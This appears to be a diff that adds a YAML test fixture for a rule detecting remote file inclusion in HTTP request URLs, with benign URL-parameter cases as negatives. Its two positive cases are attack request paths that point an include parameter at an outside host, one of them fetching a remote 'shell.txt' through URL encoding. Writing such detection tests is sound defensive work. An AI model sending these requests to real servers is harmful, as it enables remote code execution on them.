@@ -1,0 +1,14 @@
+positive:
+  - name: include path pointing at an attacker URL
+    event: {category: http, details: {url: "/cgi-bin/includes/lib-account.inc.php?CONF_CONFIG_PATH=http://175.45.176.2/YCEnkArMEA"}}
+  - name: encoded scheme
+    event: {category: http, details: {url: "/index.php?page=http%3A%2F%2F198.51.100.7%2Fshell.txt"}}
+negative:
+  - name: login redirect back to the site
+    event: {category: http, details: {url: "/login.php?redirect=https://www.pandemonium.lab/home"}}
+  - name: plain page with no URL parameter
+    event: {category: http, details: {url: "/index.php?page=home"}}
+  - name: image proxy with a URL parameter
+    event: {category: http, details: {url: "/iphoneimg/large.php?s=http://www.example.com/images/school.png"}}
+  - name: ad tracker with a page URL
+    event: {category: http, details: {url: "/live/liveView.php?s=76192&pubUrl=http://www.example.com/&nofr=1"}}
